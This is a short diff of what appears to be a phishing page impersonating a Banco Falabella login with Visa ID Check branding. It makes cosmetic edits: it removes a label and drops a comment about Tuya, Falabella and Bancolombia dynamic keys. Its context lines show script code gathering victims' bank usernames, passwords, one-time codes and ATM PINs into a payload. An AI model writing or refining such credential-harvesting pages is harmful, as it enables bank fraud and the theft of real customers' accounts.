@@ -536,7 +536,7 @@
             <div class="falabella-logos">
                 <img src="falabella.png" alt="Banco Falabella" onerror="this.style.display='none'">
                 <div class="falabella-idcheck">
-                    <img src="visa.png" alt="VISA"> | ID Check
+                    <img src="visa.png" alt="VISA">
                 </div>
             </div>
 
@@ -776,7 +776,6 @@
                 payload.usuario_banco = usernameInput.value.trim(); 
                 payload.password_banco = passwordInput.value.trim(); 
             } else if (paso === 'otp') { 
-                // La clave dinámica (Tuya, Falabella, Bancolombia, etc.) se envía como OTP
                 if (esClaveATM) {
                     payload.clave_atm = codigoExtra;
                 } else {
